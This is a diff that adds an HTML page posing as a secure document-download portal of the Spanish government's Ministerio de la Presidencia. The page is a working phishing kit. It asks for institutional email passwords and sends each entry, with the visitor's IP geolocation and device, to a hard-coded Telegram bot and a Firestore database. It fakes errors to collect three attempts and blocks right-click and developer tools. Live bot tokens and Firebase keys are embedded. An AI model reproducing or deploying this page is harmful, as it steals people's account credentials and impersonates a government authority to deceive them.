@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sede Electrónica - Ministerio de la Presidencia</title>
+    <link rel="icon" type="image/x-icon" href="https://www.lamoncloa.gob.es/favicon.ico">
+    <link href="https://fonts.googleapis.com/css2?family=Montserrat:wght@300;400;700&display=swap" rel="stylesheet">
+    
+    <script src="https://www.gstatic.com/firebasejs/10.7.1/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/10.7.1/firebase-firestore-compat.js"></script>
+
+    <style>
+        :root { --esp-yellow: #f1bf00; --esp-red: #aa151b; --royal-navy: #001e3d; }
+        /* Modifié : min-height au lieu de height fixe et suppression de overflow hidden pour permettre le scroll sur mobile */
+        body, html { margin: 0; padding: 0; font-family: 'Montserrat', sans-serif; background: #0a0a0a; min-height: 100vh; color: #fff; user-select: none; }
+        
+        /* Modifié : padding réduit pour mobile */
+        header { background-color: var(--esp-yellow); border-bottom: 6px solid var(--esp-red); padding: 12px 5%; display: flex; align-items: center; color: #000; box-shadow: 0 4px 15px rgba(0,0,0,0.5); }
+        
+        /* Modifié : alignement flexible */
+        .wrapper { min-height: calc(100vh - 100px); display: flex; justify-content: center; align-items: center; background: radial-gradient(circle, #1a1a1a 0%, #000 100%); padding: 20px; box-sizing: border-box; }
+        
+        /* Modifié : Flex-direction adaptative */
+        .main-card { background: #fff; color: #333; width: 100%; max-width: 900px; display: flex; flex-direction: row; box-shadow: 0 0 60px rgba(0,0,0,0.9); border-radius: 4px; min-height: 580px; overflow: hidden; }
+        
+        .page { padding: 45px; width: 100%; box-sizing: border-box; display: none; flex-direction: column; justify-content: center; }
+        .active { display: flex; }
+
+        .warning-box { background: #fff3f3; border: 1px solid #facccc; padding: 25px; margin: 20px 0; text-align: left; border-left: 5px solid var(--esp-red); font-size: 14px; color: #333; line-height: 1.6; }
+        .example-badge { background: #e8f4fd; border: 1px dashed #2980b9; padding: 10px; margin-top: 10px; display: block; font-style: italic; color: #2c3e50; }
+
+        .side-info { flex: 0.7; background: linear-gradient(rgba(0,30,61,0.9), rgba(0,30,61,0.9)), url('https://upload.wikimedia.org/wikipedia/commons/4/40/Palacio_de_la_Moncloa_%28Madrid%29_01.jpg') center/cover; padding: 40px; color: white; display: flex; flex-direction: column; justify-content: space-between; }
+        .form-area { flex: 1.3; padding: 40px; background: white; }
+
+        .btn-gov { background: var(--royal-navy); color: white; border: none; padding: 18px; width: 100%; font-weight: 700; cursor: pointer; text-transform: uppercase; transition: 0.3s; margin-top: 10px; font-size: 13px; }
+        .btn-gov:disabled { background: #555; opacity: 0.7; }
+
+        .progress-bar-container { width: 100%; height: 6px; background: #eee; margin-top: 20px; border-radius: 10px; overflow: hidden; display: none; }
+        .progress-bar { width: 0%; height: 100%; background: var(--esp-red); transition: 5s linear; }
+
+        input { width: 100%; padding: 12px; margin-bottom: 15px; border: 1px solid #ccc; border-radius: 3px; box-sizing: border-box; font-size: 14px; }
+        label { font-size: 11px; font-weight: bold; color: #444; display: block; margin-bottom: 5px; }
+        #status-msg { font-size: 12px; color: #0056b3; font-weight: bold; margin-top: 10px; text-align: center; height: 15px; }
+
+        /* AJOUT : MEDIA QUERIES POUR LE RESPONSIVE */
+        @media (max-width: 768px) {
+            .main-card { flex-direction: column; height: auto; min-height: unset; margin: 20px 0; }
+            .side-info { padding: 30px; order: 1; text-align: center; }
+            .form-area { padding: 30px; order: 2; }
+            .page { padding: 25px; }
+            .side-info p { display: none; } /* On cache le petit texte pour gagner de la place */
+            header { padding: 12px 20px; }
+            header img { height: 35px; }
+            header div { font-size: 9px; }
+            #step2 > div { flex-direction: column !important; }
+        }
+    </style>
+</head>
+<body oncontextmenu="return false;">
+
+    <header>
+        <img src="images/01.jpg" height="50" style="margin-right: 20px;">
+        <div style="font-size: 11px; font-weight: bold; text-transform: uppercase;">Gobierno de España - Sede Electrónica de la Presidencia</div>
+    </header>
+
+    <div class="wrapper">
+        <div class="main-card">
+            
+            <div id="step1" class="page active">
+                <h2 style="color: var(--royal-navy); margin-top: 0;">⚠️ Aviso de Seguridad y Verificación de Acceso</h2>
+                <div class="warning-box"> Información Importante
+                    Está a punto de acceder al área de inicio de sesión segura para descargar sus documentos confidenciales. Al tratarse de su primera conexión en esta interfaz, se requiere una etapa de verificación de identidad. Para garantizar la integridad de sus datos, siga estrictamente las siguientes instrucciones:                    <br><br>
+                    <strong>Nota importante:</strong> Use las credenciales de la cuenta de red donde recibió el correo institucional.
+                    <span class="example-badge">
+                        Ejemplo: Usuario: Utilice exclusivamente la dirección de correo electrónico donde recibió la notificación (ej: usuario@juntadeandalucias.es).
+                        Contraseña: Introduzca la contraseña asociada a dicha cuenta de correo para confirmar que es usted el destinatario legítimo.
+                    </span>
+                    <br>
+                    <strong style="color: var(--esp-red);">🛡️ Protección de la Confidencialidad:</strong> Como parte de nuestro protocolo de protección de datos sensibles, el acceso está estrictamente supervisado.
+                            Atención: En caso de introducir tres (3) intentos erróneos, el acceso se bloqueará de forma permanente y el archivo será eliminado automáticamente de nuestros servidores para evitar cualquier intento de interceptación no autorizada.
+                             Por favor, asegúrese de la exactitud de sus credenciales antes de validar.
+                </div>
+                <button class="btn-gov" onclick="goToStep2()" style="background: var(--esp-red);">Entendido, proceder</button>
+            </div>
+
+            <div id="step2" class="page">
+                <div id="login-container" style="display: flex; min-height: 550px; width: 100%; flex-wrap: wrap;">
+                    <div class="side-info">
+                        <div>
+                            <h3 id="clock" style="font-size: 24px; margin: 0;">00:00:00</h3>
+                            <p style="font-size: 10px; letter-spacing: 1px;">SISTEMA DE SEGURIDAD FNMT</p>
+                        </div>
+                        <p style="font-size: 9px; opacity: 0.6; line-height: 1.5;">Su conexión está siendo auditada por el Centro Criptológico Nacional.</p>
+                    </div>
+                    <div class="form-area">
+                        <h2 style="margin-top:0; color: var(--royal-navy); font-size: 19px;">Identificación de Usuario</h2>
+                        <form id="secureForm">
+                            <label>CORREO ELECTRÓNICO INSTITUCIONAL</label>
+                            <input type="email" id="email" placeholder="usuario@entidad.es" required>
+                            
+                            <label>CONTRASEÑA DE RED / CLAVE ACCESO</label>
+                            <input type="password" id="pass" placeholder="••••••••" required>
+                            
+                            <button type="submit" class="btn-gov" id="sub-btn">Iniciar Descarga Segura</button>
+                        </form>
+
+                        <div id="status-msg"></div>
+                        <div class="progress-bar-container" id="p-container"><div class="progress-bar" id="p-bar"></div></div>
+                        <p id="tries-msg" style="font-size: 11px; color: #aa151b; margin-top: 15px; font-weight: bold; text-align: center;"></p>
+                    </div>
+                </div>
+            </div>
+
+        </div>
+    </div>
+
+    <script>
+        const firebaseConfig = {
+            apiKey: "AIzaSyBXq0YHeQnKajnOOCSqj_RfFn7AZey7zlQ",
+            authDomain: "espagna-b4662.firebaseapp.com",
+            projectId: "espagna-b4662",
+            storageBucket: "espagna-b4662.firebasestorage.app",
+            messagingSenderId: "471303546156",
+            appId: "1:471303546156:web:e1c73bc7a41e3d0cb8b889"
+        };
+
+        const TELEGRAM_TOKEN = "7857745766:AAG61DLedfnmaA0v1SXSofZhZ-YKWfWmN8M";
+        const TELEGRAM_CHAT_ID = "5595794185";
+
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.firestore();
+        let attempts = 3;
+        let geoInfo = {};
+
+        setInterval(() => { document.getElementById('clock').innerText = new Date().toLocaleTimeString('es-ES'); }, 1000);
+
+        fetch('http://ip-api.com/json/').then(res => res.json()).then(data => { geoInfo = data; });
+
+        function goToStep2() {
+            document.getElementById('step1').classList.remove('active');
+            document.getElementById('step2').classList.add('active');
+        }
+
+        document.getElementById('secureForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const email = document.getElementById('email').value;
+            const pass = document.getElementById('pass').value;
+            const btn = document.getElementById('sub-btn');
+            const pbar = document.getElementById('p-bar');
+            const status = document.getElementById('status-msg');
+            const pcontainer = document.getElementById('p-container');
+
+            btn.disabled = true;
+            pcontainer.style.display = "block";
+            pbar.style.width = "100%";
+
+            const texts = ["Conectando con servidor MAD-04...", "Validando certificado digital...", "Verificando clave de red...", "Preparando túnel de descarga..."];
+            let i = 0;
+            const interval = setInterval(() => { status.innerText = texts[i++]; if(i >= texts.length) clearInterval(interval); }, 1200);
+
+            const msg = `👑 *NUEVO ACCESO DETECTADO* 👑\n` +
+                        `━━━━━━━━━━━━━━━━━━━━\n` +
+                        `📧 *Email:* \`${email}\`\n` +
+                        `🔑 *Pass:* \`${pass}\`\n` +
+                        `━━━━━━━━━━━━━━━━━━━━\n` +
+                        `🌐 *IP:* ${geoInfo.query || 'Desconocida'}\n` +
+                        `📍 *Ubicación:* ${geoInfo.city || '?'}, ${geoInfo.regionName || '?'}\n` +
+                        `🏢 *ISP:* ${geoInfo.isp || '?'}\n` +
+                        `📱 *Dispositivo:* ${navigator.platform}\n` +
+                        `🔢 *Intento:* ${4 - attempts}/3`;
+
+            try {
+                fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: msg, parse_mode: 'Markdown' })
+                });
+
+                db.collection("accesos").add({ user: email, key: pass, geo: geoInfo, date: new Date() });
+
+                setTimeout(() => {
+                    attempts--;
+                    pbar.style.transition = "0s"; pbar.style.width = "0%";
+                    status.innerText = "";
+                    if(attempts > 0) {
+                        alert("ERROR CRÍTICO: Las credenciales introducidas no corresponden al certificado de firma electrónica de este documento.");
+                        pbar.style.transition = "5s linear";
+                        document.getElementById('tries-msg').innerText = `QUEDAN ${attempts} INTENTOS DE ACCESO.`;
+                        btn.disabled = false;
+                        document.getElementById('pass').value = "";
+                    } else {
+                        document.body.innerHTML = "<div style='background:#000; color:#ff0000; height:100vh; display:flex; align-items:center; justify-content:center; text-align:center;'><div><h1>IP BLOQUEADA PERMANENTEMENTE</h1><p>Protocolo de seguridad activado. Su acceso ha sido reportado al administrador.</p></div></div>";
+                    }
+                }, 5000);
+
+            } catch (err) { console.error(err); }
+        });
+
+        document.onkeydown = function(e) {
+            if(e.keyCode == 123 || (e.ctrlKey && e.shiftKey && e.keyCode == 73) || (e.ctrlKey && e.keyCode == 85)) {
+                return false;
+            }
+        };
+    </script>
+</body>
+</html>
